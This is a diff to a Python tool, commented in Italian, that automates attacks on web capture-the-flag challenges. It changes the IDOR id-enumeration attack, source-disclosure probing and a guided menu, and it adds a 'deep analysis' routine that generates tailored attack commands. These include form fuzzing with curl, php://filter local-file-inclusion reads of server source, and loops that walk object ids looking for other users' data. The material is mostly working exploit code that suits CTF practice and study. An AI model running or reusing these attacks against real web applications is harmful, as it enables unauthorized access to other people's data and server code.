@@ -745,6 +745,11 @@ def attack_source(start, pages, got):
                     cands.append(nu)
     paths = {urllib.parse.urlsplit(p["url"])._replace(query="", fragment="").geturl()
              for p in pages} | {start.split("?")[0]}
+    for p in pages:                                  # anche le action dei form (es. handler.php)
+        for act in re.findall(r'action=["\']([^"\'#]+)["\']', p["body"], re.I):
+            au = urllib.parse.urljoin(p["url"], act)
+            if urllib.parse.urlsplit(au).netloc == host:
+                paths.add(au.split("?")[0])
     for base in paths:                               # 2) sintetizzati su ogni path visto
         for q in ("?source", "?s", "?show_source", "?showsource", "?view-source", "?code"):
             cands.append(base + q)
@@ -765,6 +770,8 @@ def attack_source(start, pages, got):
         grab(txt, f"sorgente {u}")
         if got:
             return got
+        if txt in SRC_FOUND.values():                # stesso file via ?source/?s/.bak: una volta
+            continue
         SRC_FOUND[u] = txt
         _scan_source({u: txt})                       # popola _SRC_SECRETS + rileva sink
         if _magic_try(start, txt, grab, got):        # type-juggle md5 troncato
@@ -2076,26 +2083,21 @@ def attack_ssti(start, inv, got):
     return got
 
 
-_IDOR_NOUNS = ("note", "notes", "user", "users", "item", "items", "post", "posts",
-               "order", "orders", "profile", "account", "file", "files", "doc", "docs",
-               "message", "messages", "msg", "product", "products", "card", "nft",
-               "comment", "comments", "ticket", "invoice", "report", "paste", "download")
-
 def attack_idor(start, pages, got):
-    """IDOR / enumerazione id su una risorsa: trova pattern '/<risorsa>/<numero>' nei
-    link e nel JS gia' visti e prova nomi di risorsa comuni (anche sotto /api/), poi
-    scorre gli id cercando i dati ALTRUI con la flag. Classe note/paste/profili per id
-    (es. una API /api/note/<id> enumerabile)."""
+    """IDOR / enumerazione id su una risorsa: trova i pattern '/<risorsa>/<numero>'
+    REALMENTE presenti nei link e nel JS gia' visti e scorre gli id cercando i dati
+    ALTRUI con la flag. Nessun nome di endpoint indovinato (niente overfit/flood)."""
     grab = _grab(got)
     blob = "\n".join((b or "") for _, b in SEEN) + \
            "\n" + "\n".join((p.get("body") or "") for p in (pages or []))
+    # SOLO pattern id REALI visti nelle pagine/JS (/<risorsa>/<numero>): niente nomi di
+    # endpoint indovinati (sarebbero overfit di altre challenge + flood di 404 inutili).
     templates = set()
     for pref, _n in re.findall(
             r'((?:https?://[\w.:-]+)?(?:/[A-Za-z_][\w-]*)+/)(\d{1,7})(?![\w])', blob):
         templates.add(urllib.parse.urljoin(start, pref) + "{}")
-    for pre in ("api/", "api/v1/", "", "rest/"):
-        for n in _IDOR_NOUNS:
-            templates.add(urllib.parse.urljoin(start, pre + n + "/") + "{}")
+    if not templates:
+        return got
     budget = [320]
     for t in sorted(templates):
         alive = 0
@@ -2302,7 +2304,7 @@ def _auto_solve(start, inv, pages, got):
     for name, fn in (("sorgente esposta (?s/?source/show_source/.phps): leggi + scansiona",
                       lambda: attack_source(start, pages, got)),
                      ("access control / elevazione", lambda: attack_elevate(start, inv, got)),
-                     ("IDOR / enumerazione id (/api/note/<id>, /user/<id>, ...)",
+                     ("IDOR / enumerazione id (/<risorsa>/<numero> enumerabile)",
                       lambda: attack_idor(start, pages, got)),
                      ("token/identita' in URL (es. base64(username) -> admin)",
                       lambda: attack_token_identity(start, inv, got)),
@@ -3122,6 +3124,58 @@ def _try_methods(base, got):
             return
 
 
+def _precooked(start, inv, pages):
+    """Comandi SU MISURA costruiti SOLO dai reperti reali di QUESTO sito (action e nomi
+    campo veri, parametri visti, endpoint id-based visti). Nessun nome di altra challenge."""
+    sp = urllib.parse.urlsplit(start)
+    base = f"{sp.scheme}://{sp.netloc}/"
+    out = []
+    for f in inv["forms"][:3]:
+        flds = [n for n, ty, _ in f["fields"] if ty not in _SKIP_FIELD and n]
+        if flds:
+            probe = "&".join(f"{n}=FUZZ" for n in flds)
+            out.append(f"    $ curl -s '{f['action']}' --data '{probe}'"
+                       f"      (campi reali: {', '.join(flds)}; sostituisci FUZZ col payload)")
+    for k in sorted({k for _, k in inv["params"]}):
+        out.append(f"    $ curl -s '{base}?{k}=php://filter/convert.base64-encode/resource=index.php'"
+                   f" | base64 -d      (se ?{k}= e' una LFI, leggi il sorgente server-side)")
+    # endpoint id-based REALMENTE presenti nelle pagine
+    for p in (pages or []):
+        for m in re.findall(r'(?:href|src|action)=["\']([^"\'#]+)["\']', p["body"], re.I):
+            mu = urllib.parse.urljoin(p["url"], m)
+            if urllib.parse.urlsplit(mu).netloc == sp.netloc and re.search(r'/\d+(?:$|[?/])', mu):
+                ep = re.sub(r'/\d+(?=$|[?/])', "/", mu).rstrip("/") + "/"
+                out.append(f"    $ for i in $(seq 0 50); do curl -s '{ep}'$i; done"
+                           f" | grep -aoE 'flag\\{{[^}}]*\\}}'      (IDOR su endpoint reale)")
+                break
+    return out
+
+
+def _deep_analysis(start, pages, inv, got):
+    """Analisi profonda per 'flag non trovata': legge i sorgenti esposti del sito
+    (?source/.bak/.phps/php://filter), li CLASSIFICA (sink/secret/SQLi/gate) e mostra il
+    codice + le prossime mosse, poi precuoce comandi su misura dai reperti reali. Tutto
+    statico/deterministico: nessuna IA. Puo' trovare la flag gia' leggendo il sorgente."""
+    attack_source(start, pages, got)                 # legge + puo' pescare la flag
+    if got:
+        return got
+    if SRC_FOUND:
+        _print_source(_scan_source(SRC_FOUND), SRC_FOUND)
+        for u, txt in list(SRC_FOUND.items())[:2]:   # il codice, per lettura passo-passo
+            body = txt.strip()
+            print(f"\n  --- sorgente {u} (primi 1800 char) ---")
+            print("  " + body[:1800].replace("\n", "\n  "))
+    else:
+        print("\n  nessun sorgente esposto: prova  ?source / .bak / .git , oppure "
+              "php://filter su un parametro ?page=/?file= (vedi comandi sotto).")
+    pc = _precooked(start, inv, pages)
+    if pc:
+        print("\n  COMANDI SU MISURA (solo reperti di QUESTO sito):")
+        for line in pc:
+            print(line)
+    return got
+
+
 def _alternatives(url, inv, frags, cand=None, pages=None):
     """Costruisce le ALTERNATIVE (menu guidato) da cio' che e' stato trovato. Ogni
     voce porta passi COPIA-INCOLLA e, dove possibile, un "run" che ESEGUE la tecnica
@@ -3133,6 +3187,16 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
     base = f"{_sp.scheme}://{_sp.netloc}/"
     start, pages = url, pages or []
     alts = []
+
+    # SEMPRE per prima: analisi profonda (legge i sorgenti del sito, li classifica e
+    # precuoce i comandi per QUESTA challenge). E' il passo che porta alla flag quando
+    # l'automatico non chiude.
+    alts.append({"t": "ANALISI PROFONDA: leggi i sorgenti del sito + comandi su misura",
+        "term": ["premi il numero: legge i sorgenti esposti (?source/.bak/php://filter), li",
+                 "classifica (sink/secret/SQLi/gate) e precuoce i comandi per QUESTO sito"],
+        "chrome": ["Sources (Ctrl+P): apri index/handler e i .js; cerca il sink "
+                   "(system/exec/include/eval/==/SELECT)"],
+        "run": lambda got: _deep_analysis(start, pages, inv, got)})
 
     if cand:
         alts.append({"t": "Possibili flag non standard (verifica a mano)",
@@ -3180,15 +3244,16 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
                f"    b = U.urlopen('{_ep}%d' % i).read().decode('utf-8','replace')",
                "    if 'flag{' in b: print(i, b); break"]
     else:
-        _term = [f"for i in $(seq 0 60); do curl -s '{base}api/note/'$i; done "
-                 "| grep -aoE 'flag\\{[^}]*\\}'",
-                 f"prova:  {base}api/user/<id> , {base}note/<id> , {base}?id=<id>"]
-        _py = ["import urllib.request as U",
+        _term = ["nessun endpoint id-based (/<risorsa>/<numero>) trovato sul sito.",
+                 "cercalo in Network/Sources, poi enumera l'id:",
+                 f"for i in $(seq 0 60); do curl -s '{base}<endpoint>/'$i; done | grep -aoE 'flag\\{{[^}}]*\\}}'"]
+        _py = ["# individua prima l'endpoint reale (Network: chiamate con un /<numero> nell'URL)",
+               "import urllib.request as U",
                "for i in range(0, 80):",
-               f"    b = U.urlopen('{base}api/note/%d' % i).read().decode('utf-8','replace')",
+               "    b = U.urlopen('<endpoint>/%d' % i).read().decode('utf-8','replace')",
                "    if 'flag{' in b: print(b); break"]
     alts.append({"t": "IDOR / API: id enumerabili"
-                 + (f"  (visti: {_idor_eps[0]}<id>)" if _idor_eps else " (/api/note/<id>, /user/<id>)"),
+                 + (f"  (visti: {_idor_eps[0]}<id>)" if _idor_eps else " (cerca /<risorsa>/<numero>)"),
         "term": _term, "py": _py,
         "run": lambda got: attack_idor(start, pages, got),
         "chrome": ["Network: guarda le chiamate /api/... e cambia l'id nell'URL"]})
@@ -3232,7 +3297,7 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
             chrome.append(f"Elements: cambia  name=\"{pw[0]}\"  in  name=\"{pw[0]}[]\"  e invia")
         if visible:                               # valore forzato dal sorgente (switch/opzioni)
             chrome.append("se c'e' una <select>: Elements -> aggiungi una <option> col valore "
-                          "scritto nel sorgente (es. 'pretty please') e invialo")
+                          "ESATTO scritto nel sorgente (il valore atteso dallo switch/if) e invialo")
         if hidden:
             term.append(_form_curl(f, lambda n, ty, v: ("0" if v.lstrip("-").isdigit()
                         else "admin") if ty == "hidden" else v) + "   (prezzo/id/ruolo falsati)")
@@ -3393,7 +3458,7 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
 
     alts.append({"t": "Metodo HTTP / header della risposta",
         "term": [f"curl -i '{base}'                 (leggi TUTTI gli header)",
-                 f"curl -i -X FLAG '{base}'          (metodo custom: 'e tutto una convenzione')",
+                 f"curl -i -X FLAG '{base}'          (metodo HTTP custom: a volte sblocca la flag)",
                  f"curl -i -X OPTIONS '{base}'       (metodi permessi)"],
         "py": ["import urllib.request as U",
                f"r = U.urlopen(U.Request('{base}', method='FLAG'))   # metodo custom",
